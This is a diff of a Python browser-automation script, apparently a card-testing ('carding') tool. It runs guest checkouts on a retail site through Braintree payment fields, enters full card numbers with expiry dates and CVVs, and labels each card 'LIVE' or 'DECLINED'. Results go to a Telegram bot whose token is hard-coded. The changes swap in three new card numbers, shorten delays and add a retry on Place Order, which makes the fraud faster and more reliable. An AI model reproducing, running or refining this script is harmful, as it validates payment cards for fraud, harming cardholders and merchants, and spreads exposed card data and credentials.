@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  micks_test.py — v31 — fast + robust response reader
+#  micks_test.py — v32 — fast poll + requests-first + retry
 # ============================================================
 
 import os
@@ -17,9 +17,9 @@ TG_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
 TG_CHAT_ID = "6843321125"
 
 TEST_CARDS = [
-    "5278958769982789|10|2028|827",
-    "5264120018866786|07|2029|957",
-    "4299270022162615|10|2028|788",
+    "4387350000160030|01|2027|874",
+    "5143773230469636|06|2029|884",
+    "5178057310420059|10|2027|566",
 ]
 
 CUSTOMER = {
@@ -152,8 +152,28 @@ def _get_charge_dict():
     return {}
 
 
+def find_charge_in_page_data(page_data):
+    """Try charge_response key first, then scan requests. Returns dict or None."""
+    if not page_data:
+        return None
+    cr_raw = page_data.get("charge_response")
+    if cr_raw:
+        try:
+            return json.loads(cr_raw) if isinstance(cr_raw, str) else cr_raw
+        except Exception:
+            pass
+    reqs = page_data.get("requests") or []
+    for r in reversed(reqs):
+        url = (r.get("url") or "").lower()
+        if "guestbraintreepostpayment" in url and r.get("response"):
+            try:
+                return json.loads(r["response"])
+            except Exception:
+                pass
+    return None
+
+
 def extract_result(charge: dict, page_data: dict = None) -> tuple:
-    """Return (status, error_code, error_msg, source) — tries every path."""
     status = error_code = error_msg = None
     source = "none"
 
@@ -179,17 +199,17 @@ def extract_result(charge: dict, page_data: dict = None) -> tuple:
                     error_msg = str(tds)[:200]
                 source = "charge.ThreeDSecureResponse"
 
-    if page_data:
+    if page_data and not error_msg:
         reqs = page_data.get("requests") or []
         for r in reversed(reqs):
             url = (r.get("url") or "").lower()
             if "guestbraintreepostpayment" in url and r.get("response"):
                 try:
                     j = json.loads(r["response"])
-                    if not status:
+                    if status is None:
                         status = j.get("Status")
                     e = j.get("ErrorDetails") or {}
-                    if not error_code:
+                    if error_code is None:
                         error_code = e.get("ErrorCode")
                     if not error_msg:
                         error_msg = e.get("ErrorMessage")
@@ -214,10 +234,10 @@ def classify_micks(status, error_code, error_msg):
         return "DECLINED — Call Issuer"
     if "insufficient" in msg:
         return "LIVE — Insufficient Funds"
-    if status == 2:
-        return f"DECLINED — {error_msg or 'Declined'}"
     if "gateway rejected" in msg:
         return f"DECLINED — Gateway: {error_msg[:80]}"
+    if status == 2:
+        return f"DECLINED — {error_msg or 'Declined'}"
     return f"ERROR — {error_msg or f'Status {status}'}"
 
 
@@ -243,25 +263,25 @@ async def test_card(page, card_full, card_index, total_cards):
         await page.wait_for_load_state("domcontentloaded", timeout=30000)
     except Exception:
         pass
-    await page.wait_for_timeout(2000)
+    await page.wait_for_timeout(1500)
 
     try:
         for sel in ['button:has-text("ACCEPT ALL")', 'button:has-text("Accept All")', 'button:has-text("Accept")']:
             btn = page.locator(sel).first
             if await btn.count() > 0:
                 await btn.click()
-                await page.wait_for_timeout(700)
+                await page.wait_for_timeout(500)
                 break
     except Exception:
         pass
 
-    # STEP 0.5: SHIPPING → ISLE OF MAN (skip phoneCountry)
+    # STEP 0.5: SHIPPING → ISLE OF MAN
     log("changing shipping to Isle of Man")
     try:
         change_btn = page.locator('a:has-text("Change Shipping Country"), button:has-text("Change Shipping Country")').first
         if await change_btn.count() > 0:
             await change_btn.click()
-            await page.wait_for_timeout(1500)
+            await page.wait_for_timeout(1000)
 
         selected = await page.evaluate("""() => {
             const sels = document.querySelectorAll('select');
@@ -280,16 +300,16 @@ async def test_card(page, card_full, card_index, total_cards):
         }""")
         if selected:
             log("✓ Isle of Man selected (shipping)")
-        await page.wait_for_timeout(1200)
+        await page.wait_for_timeout(800)
 
         confirm = page.locator('button:has-text("Confirm"), button:has-text("Save"), button:has-text("Update")').first
         if await confirm.count() > 0:
             await confirm.click()
-            await page.wait_for_timeout(1500)
+            await page.wait_for_timeout(1000)
     except Exception as e:
         log(f"shipping change err: {e}")
 
-    await page.wait_for_timeout(1000)
+    await page.wait_for_timeout(500)
 
     # STEP 1: CHECKOUT → GUEST
     log("clicking Checkout")
@@ -300,7 +320,7 @@ async def test_card(page, card_full, card_index, total_cards):
     except Exception:
         pass
 
-    await page.wait_for_timeout(1500)
+    await page.wait_for_timeout(1000)
 
     log("clicking Guest Checkout")
     guest_clicked = False
@@ -334,7 +354,7 @@ async def test_card(page, card_full, card_index, total_cards):
         await tg_send_text(f"💳 Card {card_index}: Guest Checkout not found")
         return ("GUEST_CHECKOUT_NOT_FOUND", time.time() - start_time)
 
-    await page.wait_for_timeout(2000)
+    await page.wait_for_timeout(1500)
 
     # STEP 2: FILL FORM
     log("filling form")
@@ -345,11 +365,11 @@ async def test_card(page, card_full, card_index, total_cards):
             if await loc.count() > 0:
                 await loc.scroll_into_view_if_needed()
                 await loc.click()
-                await page.wait_for_timeout(60)
+                await page.wait_for_timeout(40)
                 await loc.fill("")
-                await page.wait_for_timeout(50)
-                await loc.type(value, delay=10)
-                await page.wait_for_timeout(60)
+                await page.wait_for_timeout(30)
+                await loc.type(value, delay=8)
+                await page.wait_for_timeout(40)
                 log(f"✓ filled #{elem_id}")
                 return True
         except Exception:
@@ -369,7 +389,7 @@ async def test_card(page, card_full, card_index, total_cards):
     await fill_by_id('delivery-county', CUSTOMER['county'])
     await fill_by_id('delivery-post-code', CUSTOMER['postcode'])
 
-    # Country → Isle of Man (JS, skip phoneCountry)
+    # Country → Isle of Man
     try:
         selected = await page.evaluate("""() => {
             const sels = document.querySelectorAll('select');
@@ -388,37 +408,35 @@ async def test_card(page, card_full, card_index, total_cards):
         }""")
         if selected:
             log("✓ checkout country = Isle of Man")
-            await page.wait_for_timeout(400)
+            await page.wait_for_timeout(300)
     except Exception as e:
         log(f"checkout country err: {e}")
 
-    # STEP 3: CLICK "Card" — Braintree option
+    # STEP 3: CLICK "Card"
     log("clicking Card option")
-    card_clicked = False
     try:
         await page.locator('.braintree-option__card').first.click(timeout=5000)
-        card_clicked = True
-        log("✓ Card clicked via .braintree-option__card")
+        log("✓ Card clicked")
     except Exception as e:
         log(f"⚠ .braintree-option__card err: {e}")
 
-    await page.wait_for_timeout(2000)
+    await page.wait_for_timeout(1200)
 
-    # STEP 4: FILL CARD — Braintree Hosted Fields via iframe NAME
-    log("filling card via braintree-hosted-field iframes")
+    # STEP 4: FILL CARD
+    log("filling card via iframes")
 
     async def fill_braintree_field(field_name, value, label):
         try:
             fl = page.frame_locator(f'iframe[name="braintree-hosted-field-{field_name}"]')
             inp = fl.locator('input').first
-            await inp.wait_for(state="visible", timeout=6000)
-            await inp.click(timeout=3000)
-            await page.wait_for_timeout(150)
+            await inp.wait_for(state="visible", timeout=5000)
+            await inp.click(timeout=2500)
+            await page.wait_for_timeout(100)
             await inp.fill("")
-            await page.wait_for_timeout(60)
-            await inp.type(value, delay=20)
-            await page.wait_for_timeout(150)
-            log(f"✓ {label} (iframe[name=braintree-hosted-field-{field_name}])")
+            await page.wait_for_timeout(40)
+            await inp.type(value, delay=15)
+            await page.wait_for_timeout(100)
+            log(f"✓ {label}")
             return True
         except Exception as e:
             log(f"⚠ {label} frame_locator failed: {e}")
@@ -426,11 +444,11 @@ async def test_card(page, card_full, card_index, total_cards):
         try:
             fl = page.frame_locator(f'iframe[id^="braintree-hosted-field-{field_name}"]')
             inp = fl.locator('input').first
-            await inp.wait_for(state="visible", timeout=3000)
+            await inp.wait_for(state="visible", timeout=2500)
             await inp.click(timeout=2000)
             await inp.fill("")
-            await inp.type(value, delay=20)
-            log(f"✓ {label} (iframe[id^=...{field_name}])")
+            await inp.type(value, delay=15)
+            log(f"✓ {label} (id fallback)")
             return True
         except Exception as e:
             log(f"⚠ {label} id fallback failed: {e}")
@@ -440,22 +458,22 @@ async def test_card(page, card_full, card_index, total_cards):
                 try:
                     inp = frame.locator('input').first
                     if await inp.count() > 0:
-                        await inp.click(timeout=2000)
+                        await inp.click(timeout=1500)
                         await inp.fill("")
-                        await inp.type(value, delay=20)
-                        log(f"✓ {label} (frame scan: {frame.url[:60]})")
+                        await inp.type(value, delay=15)
+                        log(f"✓ {label} (frame scan)")
                         return True
                 except Exception:
                     continue
 
-        log(f"⚠ {label} not found at all")
+        log(f"⚠ {label} not found")
         return False
 
     await fill_braintree_field("number", cc, "CardNumber")
     await fill_braintree_field("expiration", exp, "Expiration")
     await fill_braintree_field("cvv", cvv, "CVV")
 
-    await page.wait_for_timeout(1000)
+    await page.wait_for_timeout(600)
 
     # STEP 5: TERMS
     log("checking terms")
@@ -476,7 +494,7 @@ async def test_card(page, card_full, card_index, total_cards):
                     if not is_checked:
                         await cb.scroll_into_view_if_needed()
                         await cb.click(force=True)
-                        await page.wait_for_timeout(400)
+                        await page.wait_for_timeout(300)
                     log("✓ terms checked")
                     break
             except Exception:
@@ -484,66 +502,73 @@ async def test_card(page, card_full, card_index, total_cards):
     except Exception as e:
         log(f"terms err: {e}")
 
-    # STEP 6: PLACE ORDER
+    # STEP 6: PLACE ORDER (+ retry once if no charge in 3s)
     log("clicking Place Order")
-    try:
-        place_btn = page.locator('#cardSubmission').first
-        if await place_btn.count() > 0:
-            await place_btn.scroll_into_view_if_needed()
-            await place_btn.click()
-            log("✓ Place Order clicked")
-    except Exception as e:
-        log(f"place order err: {e}")
 
-    # STEP 7: POLL — fast 2s, break on first charge OR ErrorDetails
-    log("polling for charge (2s ticks)...")
-    charge_found = False
+    async def click_place_order():
+        try:
+            place_btn = page.locator('#cardSubmission').first
+            if await place_btn.count() > 0:
+                await place_btn.scroll_into_view_if_needed()
+                await place_btn.click()
+                log("✓ Place Order clicked")
+                return True
+        except Exception as e:
+            log(f"place order err: {e}")
+        return False
+
+    await click_place_order()
+
+    # STEP 7: POLL — 1s ticks, requests-first, retry Place Order once
+    log("polling (1s ticks)...")
+    charge = None
     page_data = None
-    for i in range(20):
-        await page.wait_for_timeout(2000)
+    retried = False
+    for i in range(25):
+        await page.wait_for_timeout(1000)
         try:
             page_data = await page.evaluate("() => window.__micksCaptured || null")
-            if page_data:
-                cr_raw = page_data.get("charge_response")
-                if cr_raw and not captured["charge_response"]:
-                    captured["charge_response"] = json.loads(cr_raw) if isinstance(cr_raw, str) else cr_raw
-                    charge_found = True
-                    log(f"✓ charge captured at {(i+1)*2}s")
-                if page_data.get("lookup_response") and not captured["lookup_response"]:
-                    lr = page_data["lookup_response"]
-                    captured["lookup_response"] = json.loads(lr) if isinstance(lr, str) else lr
-
-                if not captured["charge_response"]:
-                    reqs = page_data.get("requests") or []
-                    for r in reversed(reqs):
-                        url = (r.get("url") or "").lower()
-                        if "guestbraintreepostpayment" in url and r.get("response"):
-                            try:
-                                captured["charge_response"] = json.loads(r["response"])
-                                charge_found = True
-                                log(f"✓ charge via requests fallback at {(i+1)*2}s")
-                                break
-                            except Exception:
-                                pass
-                if charge_found:
-                    break
+            found = find_charge_in_page_data(page_data)
+            if found:
+                charge = found
+                captured["charge_response"] = found
+                log(f"✓ charge at {(i+1)}s")
+                break
+            # retry place order once after 3s if nothing
+            if not retried and i == 2:
+                retried = True
+                log("⚠ no charge after 3s — retrying Place Order")
+                await click_place_order()
+            # grab lookup if present
+            if page_data and page_data.get("lookup_response") and not captured["lookup_response"]:
+                lr = page_data["lookup_response"]
+                captured["lookup_response"] = json.loads(lr) if isinstance(lr, str) else lr
         except Exception:
             pass
 
-    elapsed_charge = time.time() - start_time
-    log(f"charge seen after {elapsed_charge:.1f}s — waiting 1s...")
-    await page.wait_for_timeout(1000)
-
-    # Final extract
-    charge = _get_charge_dict()
-    status, ec, emsg, source = extract_result(charge, page_data)
-
-    if status is None and captured["charge_response"] is None:
-        result = "NO_RESPONSE — timeout"
-    else:
-        result = classify_micks(status, ec, emsg)
+    if charge:
+        await page.wait_for_timeout(800)
 
     elapsed = time.time() - start_time
+
+    if not charge:
+        # diagnose: last few request URLs
+        last_urls = []
+        try:
+            reqs = (page_data or {}).get("requests") or []
+            last_urls = [r.get("url", "")[:80] for r in reqs[-5:]]
+        except Exception:
+            pass
+        result = "NO_RESPONSE — timeout"
+        log(f"CARD {card_index}: {result} ({elapsed:.1f}s) last_reqs={last_urls}")
+        await tg_send_text(
+            f"💳 Card {card_index}/{total_cards}: {cc[-4:]} → {result}\n"
+            f"Time: {elapsed:.1f}s | last_reqs: {last_urls}"
+        )
+        return (result, elapsed)
+
+    status, ec, emsg, source = extract_result(charge, page_data)
+    result = classify_micks(status, ec, emsg)
     log(f"CARD {card_index} RESULT: {result} ({elapsed:.1f}s) src={source}")
 
     await tg_send_text(
@@ -556,7 +581,7 @@ async def test_card(page, card_full, card_index, total_cards):
 
 
 async def main():
-    await tg_send_text(f"🚀 Micks v31 — testing {len(TEST_CARDS)} cards (fast + robust)")
+    await tg_send_text(f"🚀 Micks v32 — fast poll + requests-first")
     log("start")
 
     results = []
